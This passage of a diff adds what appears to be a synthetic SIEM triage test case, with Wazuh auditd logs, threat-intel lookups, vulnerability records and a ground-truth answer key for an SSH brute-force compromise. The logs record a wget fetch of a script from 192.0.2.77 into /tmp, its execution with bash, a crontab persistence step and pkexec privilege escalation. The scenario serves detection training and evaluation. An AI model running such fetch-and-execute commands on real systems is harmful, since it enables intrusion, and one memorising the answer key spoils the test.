+      "timestamp": "2026-10-17T14:07:16.500+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:16",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246036.500:832): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2302 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"uname\" exe=\"/usr/bin/uname\" key=\"audit-wazuh-c\" type=EXECVE argc=2 a0=\"uname\" a1=\"-a\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "832",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/uname",
+          "command": "uname",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2302",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "uname",
+            "a1": "-a"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-evt-034",
+      "timestamp": "2026-10-17T14:07:27.200+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:27",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246047.200:833): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2305 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"wget\" exe=\"/usr/bin/wget\" key=\"audit-wazuh-c\" type=EXECVE argc=4 a0=\"wget\" a1=\"-q\" a2=\"http://192.0.2.77:8000/x.sh\" a3=\"/tmp/.x.sh\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "833",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/wget",
+          "command": "wget",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2305",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "wget",
+            "a1": "-q",
+            "a2": "http://192.0.2.77:8000/x.sh",
+            "a3": "/tmp/.x.sh"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-alert-035",
+      "timestamp": "2026-10-17T14:07:27.200+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:27",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246047.200:833): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2305 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"wget\" exe=\"/usr/bin/wget\" key=\"audit-wazuh-c\" type=EXECVE argc=4 a0=\"wget\" a1=\"-q\" a2=\"http://192.0.2.77:8000/x.sh\" a3=\"/tmp/.x.sh\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "833",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/wget",
+          "command": "wget",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2305",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "wget",
+            "a1": "-q",
+            "a2": "http://192.0.2.77:8000/x.sh",
+            "a3": "/tmp/.x.sh"
+          }
+        }
+      },
+      "rule": {
+        "id": "100240",
+        "level": 12,
+        "description": "Téléchargement d'un fichier vers un répertoire temporaire (wget/curl)",
+        "mitre": {
+          "id": [
+            "T1105"
+          ]
+        },
+        "groups": [
+          "local",
+          "linux",
+          "audit",
+          "download"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-036",
+      "timestamp": "2026-10-17T14:07:32.800+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:32",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246052.800:835): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2306 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"chmod\" exe=\"/usr/bin/chmod\" key=\"audit-wazuh-c\" type=EXECVE argc=3 a0=\"chmod\" a1=\"+x\" a2=\"/tmp/.x.sh\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "835",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/chmod",
+          "command": "chmod",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2306",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "chmod",
+            "a1": "+x",
+            "a2": "/tmp/.x.sh"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-alert-037",
+      "timestamp": "2026-10-17T14:07:32.800+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:32",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246052.800:835): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2306 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"chmod\" exe=\"/usr/bin/chmod\" key=\"audit-wazuh-c\" type=EXECVE argc=3 a0=\"chmod\" a1=\"+x\" a2=\"/tmp/.x.sh\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "835",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/chmod",
+          "command": "chmod",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2306",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "chmod",
+            "a1": "+x",
+            "a2": "/tmp/.x.sh"
+          }
+        }
+      },
+      "rule": {
+        "id": "80792",
+        "level": 3,
+        "description": "Audit: Command: /usr/bin/chmod.",
+        "mitre": {
+          "id": []
+        },
+        "groups": [
+          "audit",
+          "audit_command"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-038",
+      "timestamp": "2026-10-17T14:07:35.100+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:35",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246055.100:837): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2308 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"bash\" exe=\"/usr/bin/bash\" key=\"audit-wazuh-c\" type=EXECVE argc=2 a0=\"/bin/bash\" a1=\"/tmp/.x.sh\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "837",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/bash",
+          "command": "bash",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2308",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "/bin/bash",
+            "a1": "/tmp/.x.sh"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-alert-039",
+      "timestamp": "2026-10-17T14:07:35.100+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:35",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246055.100:837): arch=c000003e syscall=59 success=yes exit=0 ppid=2295 pid=2308 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"bash\" exe=\"/usr/bin/bash\" key=\"audit-wazuh-c\" type=EXECVE argc=2 a0=\"/bin/bash\" a1=\"/tmp/.x.sh\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "837",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/bash",
+          "command": "bash",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2308",
+          "ppid": "2295",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "/bin/bash",
+            "a1": "/tmp/.x.sh"
+          }
+        }
+      },
+      "rule": {
+        "id": "80792",
+        "level": 3,
+        "description": "Audit: Command: /usr/bin/bash.",
+        "mitre": {
+          "id": []
+        },
+        "groups": [
+          "audit",
+          "audit_command"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-040",
+      "timestamp": "2026-10-17T14:07:41.900+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:41",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246061.900:839): arch=c000003e syscall=59 success=yes exit=0 ppid=2308 pid=2311 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"crontab\" exe=\"/usr/bin/crontab\" key=\"audit-wazuh-c\" type=EXECVE argc=2 a0=\"crontab\" a1=\"/tmp/.c\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "839",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/crontab",
+          "command": "crontab",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2311",
+          "ppid": "2308",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "crontab",
+            "a1": "/tmp/.c"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-alert-041",
+      "timestamp": "2026-10-17T14:07:41.900+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:41",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246061.900:839): arch=c000003e syscall=59 success=yes exit=0 ppid=2308 pid=2311 auid=1001 uid=1001 gid=1001 euid=1001 ses=7 tty=pts0 comm=\"crontab\" exe=\"/usr/bin/crontab\" key=\"audit-wazuh-c\" type=EXECVE argc=2 a0=\"crontab\" a1=\"/tmp/.c\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "839",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/crontab",
+          "command": "crontab",
+          "auid": "1001",
+          "uid": "1001",
+          "euid": "1001",
+          "pid": "2311",
+          "ppid": "2308",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "crontab",
+            "a1": "/tmp/.c"
+          }
+        }
+      },
+      "rule": {
+        "id": "100241",
+        "level": 10,
+        "description": "Modification de la crontab d'un utilisateur (persistance possible)",
+        "mitre": {
+          "id": [
+            "T1053.003"
+          ]
+        },
+        "groups": [
+          "local",
+          "linux",
+          "audit",
+          "persistence"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-042",
+      "timestamp": "2026-10-17T14:07:50.400+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:50",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246070.400:841): arch=c000003e syscall=59 success=yes exit=0 ppid=2308 pid=2315 auid=1001 uid=0 gid=0 euid=0 ses=7 tty=pts0 comm=\"pkexec\" exe=\"/usr/bin/pkexec\" key=\"audit-wazuh-c\" type=EXECVE argc=1 a0=\"pkexec\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "841",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/pkexec",
+          "command": "pkexec",
+          "auid": "1001",
+          "uid": "0",
+          "euid": "0",
+          "pid": "2315",
+          "ppid": "2308",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "pkexec"
+          }
+        }
+      }
+    },
+    {
+      "_id": "S6-alert-043",
+      "timestamp": "2026-10-17T14:07:50.400+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "auditd"
+      },
+      "predecoder": {
+        "program_name": "auditd",
+        "timestamp": "Oct 17 14:07:50",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/audit/audit.log",
+      "full_log": "type=SYSCALL msg=audit(1792246070.400:841): arch=c000003e syscall=59 success=yes exit=0 ppid=2308 pid=2315 auid=1001 uid=0 gid=0 euid=0 ses=7 tty=pts0 comm=\"pkexec\" exe=\"/usr/bin/pkexec\" key=\"audit-wazuh-c\" type=EXECVE argc=1 a0=\"pkexec\"",
+      "data": {
+        "audit": {
+          "type": "SYSCALL",
+          "id": "841",
+          "syscall": "59",
+          "success": "yes",
+          "exe": "/usr/bin/pkexec",
+          "command": "pkexec",
+          "auid": "1001",
+          "uid": "0",
+          "euid": "0",
+          "pid": "2315",
+          "ppid": "2308",
+          "session": "7",
+          "tty": "pts0",
+          "key": "audit-wazuh-c",
+          "execve": {
+            "a0": "pkexec"
+          }
+        }
+      },
+      "rule": {
+        "id": "100242",
+        "level": 12,
+        "description": "Exécution de pkexec : tentative d'élévation de privilèges possible (CVE-2021-4034)",
+        "mitre": {
+          "id": [
+            "T1068"
+          ]
+        },
+        "groups": [
+          "local",
+          "linux",
+          "audit",
+          "privilege_escalation"
+        ],
+        "firedtimes": 1
+      }
+    },
+    {
+      "_id": "S6-evt-044",
+      "timestamp": "2026-10-17T14:07:29.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "kernel"
+      },
+      "predecoder": {
+        "program_name": "kernel",
+        "timestamp": "Oct 17 14:07:29",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/kern.log",
+      "full_log": "Oct 17 14:07:29 ubu-srv01 kernel: [UFW AUDIT] OUT=eth0 SRC=192.168.56.31 DST=192.0.2.77 PROTO=TCP SPT=40122 DPT=8000",
+      "data": {
+        "srcip": "192.168.56.31",
+        "dstip": "192.0.2.77",
+        "dstport": "8000",
+        "protocol": "TCP"
+      }
+    },
+    {
+      "_id": "S6-evt-045",
+      "timestamp": "2026-10-17T14:15:00.000+0000",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "ip": "192.168.56.31"
+      },
+      "manager": {
+        "name": "wazuh-siem"
+      },
+      "decoder": {
+        "name": "sshd",
+        "parent": "sshd"
+      },
+      "predecoder": {
+        "program_name": "sshd",
+        "timestamp": "Oct 17 14:15:00",
+        "hostname": "ubu-srv01"
+      },
+      "location": "/var/log/auth.log",
+      "full_log": "Oct 17 14:15:00 ubu-srv01 sshd[2290]: Received disconnect from 192.0.2.77 port 51311:11: disconnected by user",
+      "data": {
+        "srcip": "192.0.2.77",
+        "srcport": "51311"
+      }
+    }
+  ],
+  "misp": {
+    "192.0.2.77": [
+      {
+        "id": "9601",
+        "event_id": "1610",
+        "type": "ip-src",
+        "category": "Network activity",
+        "value": "192.0.2.77",
+        "to_ids": true,
+        "timestamp": "1790000000",
+        "Event": {
+          "id": "1610",
+          "info": "Botnet de force brute SSH (Mirai-like)",
+          "threat_level_id": "2",
+          "Tag": [
+            {
+              "name": "tlp:green"
+            },
+            {
+              "name": "misp-galaxy:mitre-attack-pattern=\"Brute Force - T1110\""
+            }
+          ]
+        }
+      }
+    ]
+  },
+  "threat_intel": {
+    "192.0.2.77": {
+      "virustotal": {
+        "data": {
+          "attributes": {
+            "last_analysis_stats": {
+              "malicious": 8,
+              "suspicious": 0,
+              "harmless": 55,
+              "undetected": 31,
+              "timeout": 0
+            },
+            "reputation": -24,
+            "last_analysis_date": 1790500000,
+            "as_owner": "Example Transit",
+            "country": "DE"
+          }
+        }
+      },
+      "abuseipdb": {
+        "data": {
+          "ipAddress": "",
+          "abuseConfidenceScore": 100,
+          "totalReports": 2875,
+          "countryCode": "DE",
+          "isp": "Example Transit",
+          "usageType": "Data Center/Web Hosting/Transit",
+          "lastReportedAt": "2026-10-01T10:00:00+00:00"
+        }
+      }
+    }
+  },
+  "vulnerabilities": [
+    {
+      "_id": "003_policykit-1_CVE-2021-4034",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "type": "Wazuh",
+        "version": "v4.14.0"
+      },
+      "host": {
+        "os": {
+          "full": "Ubuntu 20.04.6 LTS (Focal Fossa)",
+          "name": "Ubuntu",
+          "platform": "ubuntu",
+          "type": "ubuntu",
+          "version": "20.04.6",
+          "kernel": "5.4.0-182-generic"
+        }
+      },
+      "package": {
+        "name": "policykit-1",
+        "version": "0.105-26ubuntu1",
+        "type": "deb",
+        "architecture": "amd64"
+      },
+      "vulnerability": {
+        "id": "CVE-2021-4034",
+        "severity": "High",
+        "score": {
+          "base": 7.8,
+          "version": "3.1"
+        },
+        "detected_at": "2026-10-01T03:12:44Z",
+        "published_at": "2022-01-28T20:15:00Z",
+        "description": "Local privilege escalation in polkit's pkexec (PwnKit).",
+        "reference": "https://nvd.nist.gov/vuln/detail/CVE-2021-4034",
+        "category": "Packages",
+        "classification": "CVSS",
+        "enumeration": "CVE",
+        "scanner": {
+          "vendor": "Wazuh"
+        },
+        "under_evaluation": false
+      },
+      "wazuh": {
+        "cluster": {
+          "name": "wazuh-siem"
+        },
+        "schema": {
+          "version": "1.0.0"
+        }
+      }
+    },
+    {
+      "_id": "003_sudo_CVE-2021-3156",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "type": "Wazuh",
+        "version": "v4.14.0"
+      },
+      "host": {
+        "os": {
+          "full": "Ubuntu 20.04.6 LTS (Focal Fossa)",
+          "name": "Ubuntu",
+          "platform": "ubuntu",
+          "type": "ubuntu",
+          "version": "20.04.6",
+          "kernel": "5.4.0-182-generic"
+        }
+      },
+      "package": {
+        "name": "sudo",
+        "version": "1.8.31-1ubuntu1",
+        "type": "deb",
+        "architecture": "amd64"
+      },
+      "vulnerability": {
+        "id": "CVE-2021-3156",
+        "severity": "High",
+        "score": {
+          "base": 7.8,
+          "version": "3.1"
+        },
+        "detected_at": "2026-10-01T03:12:44Z",
+        "published_at": "2021-01-26T21:15:00Z",
+        "description": "Sudo before 1.9.5p2 has a heap-based buffer overflow (Baron Samedit).",
+        "reference": "https://nvd.nist.gov/vuln/detail/CVE-2021-3156",
+        "category": "Packages",
+        "classification": "CVSS",
+        "enumeration": "CVE",
+        "scanner": {
+          "vendor": "Wazuh"
+        },
+        "under_evaluation": false
+      },
+      "wazuh": {
+        "cluster": {
+          "name": "wazuh-siem"
+        },
+        "schema": {
+          "version": "1.0.0"
+        }
+      }
+    },
+    {
+      "_id": "003_openssh-server_CVE-2023-38408",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "type": "Wazuh",
+        "version": "v4.14.0"
+      },
+      "host": {
+        "os": {
+          "full": "Ubuntu 20.04.6 LTS (Focal Fossa)",
+          "name": "Ubuntu",
+          "platform": "ubuntu",
+          "type": "ubuntu",
+          "version": "20.04.6",
+          "kernel": "5.4.0-182-generic"
+        }
+      },
+      "package": {
+        "name": "openssh-server",
+        "version": "1:8.2p1-4ubuntu0.5",
+        "type": "deb",
+        "architecture": "amd64"
+      },
+      "vulnerability": {
+        "id": "CVE-2023-38408",
+        "severity": "Critical",
+        "score": {
+          "base": 9.8,
+          "version": "3.1"
+        },
+        "detected_at": "2026-10-01T03:12:44Z",
+        "published_at": "2023-07-20T03:15:00Z",
+        "description": "The PKCS#11 feature in ssh-agent in OpenSSH before 9.3p2 allows remote code execution.",
+        "reference": "https://nvd.nist.gov/vuln/detail/CVE-2023-38408",
+        "category": "Packages",
+        "classification": "CVSS",
+        "enumeration": "CVE",
+        "scanner": {
+          "vendor": "Wazuh"
+        },
+        "under_evaluation": false
+      },
+      "wazuh": {
+        "cluster": {
+          "name": "wazuh-siem"
+        },
+        "schema": {
+          "version": "1.0.0"
+        }
+      }
+    },
+    {
+      "_id": "003_curl_CVE-2023-38545",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "type": "Wazuh",
+        "version": "v4.14.0"
+      },
+      "host": {
+        "os": {
+          "full": "Ubuntu 20.04.6 LTS (Focal Fossa)",
+          "name": "Ubuntu",
+          "platform": "ubuntu",
+          "type": "ubuntu",
+          "version": "20.04.6",
+          "kernel": "5.4.0-182-generic"
+        }
+      },
+      "package": {
+        "name": "curl",
+        "version": "7.68.0-1ubuntu2.18",
+        "type": "deb",
+        "architecture": "amd64"
+      },
+      "vulnerability": {
+        "id": "CVE-2023-38545",
+        "severity": "Critical",
+        "score": {
+          "base": 9.8,
+          "version": "3.1"
+        },
+        "detected_at": "2026-10-01T03:12:44Z",
+        "published_at": "2023-10-18T04:15:00Z",
+        "description": "SOCKS5 heap buffer overflow in curl.",
+        "reference": "https://nvd.nist.gov/vuln/detail/CVE-2023-38545",
+        "category": "Packages",
+        "classification": "CVSS",
+        "enumeration": "CVE",
+        "scanner": {
+          "vendor": "Wazuh"
+        },
+        "under_evaluation": false
+      },
+      "wazuh": {
+        "cluster": {
+          "name": "wazuh-siem"
+        },
+        "schema": {
+          "version": "1.0.0"
+        }
+      }
+    },
+    {
+      "_id": "003_libc6_CVE-2023-4911",
+      "agent": {
+        "id": "003",
+        "name": "UBU-SRV01",
+        "type": "Wazuh",
+        "version": "v4.14.0"
+      },
+      "host": {
+        "os": {
+          "full": "Ubuntu 20.04.6 LTS (Focal Fossa)",
+          "name": "Ubuntu",
+          "platform": "ubuntu",
+          "type": "ubuntu",
+          "version": "20.04.6",
+          "kernel": "5.4.0-182-generic"
+        }
+      },
+      "package": {
+        "name": "libc6",
+        "version": "2.31-0ubuntu9.9",
+        "type": "deb",
+        "architecture": "amd64"
+      },
+      "vulnerability": {
+        "id": "CVE-2023-4911",
+        "severity": "High",
+        "score": {
+          "base": 7.8,
+          "version": "3.1"
+        },
+        "detected_at": "2026-10-01T03:12:44Z",
+        "published_at": "2023-10-03T18:15:00Z",
+        "description": "Buffer overflow in the GNU C Library's dynamic loader ld.so (Looney Tunables).",
+        "reference": "https://nvd.nist.gov/vuln/detail/CVE-2023-4911",
+        "category": "Packages",
+        "classification": "CVSS",
+        "enumeration": "CVE",
+        "scanner": {
+          "vendor": "Wazuh"
+        },
+        "under_evaluation": false
+      },
+      "wazuh": {
+        "cluster": {
+          "name": "wazuh-siem"
+        },
+        "schema": {
+          "version": "1.0.0"
+        }
+      }
+    }
+  ],
+  "ground_truth": {
+    "verdict": "true_positive",
+    "techniques": [
+      "T1110.001",
+      "T1078",
+      "T1105",
+      "T1053.003"
+    ],
+    "acceptable_techniques": [
+      "T1110",
+      "T1021.004",
+      "T1021",
+      "T1059.004",
+      "T1059",
+      "T1068",
+      "T1053",
+      "T1078.003",
+      "T1548",
+      "T1548.003",
+      "T1082",
+      "T1033"
+    ],
+    "key_events": [
+      "S6-evt-005",
+      "S6-evt-023",
+      "S6-evt-028",
+      "S6-evt-030",
+      "S6-evt-034",
+      "S6-evt-038",
+      "S6-evt-040",
+      "S6-evt-042"
+    ],
+    "malicious_iocs": [
+      "192.0.2.77"
+    ],
+    "correlation": {
+      "pattern": "ssh_bruteforce_compromise",
+      "user": "deploy",
+      "source_ip": "192.0.2.77",
+      "alerts": [
+        "S6-alert-027",
+        "S6-alert-029",
+        "S6-alert-035",
+        "S6-alert-041",
+        "S6-alert-043"
+      ]
+    },
+    "network_event": "S6-evt-044"
+  }
+}
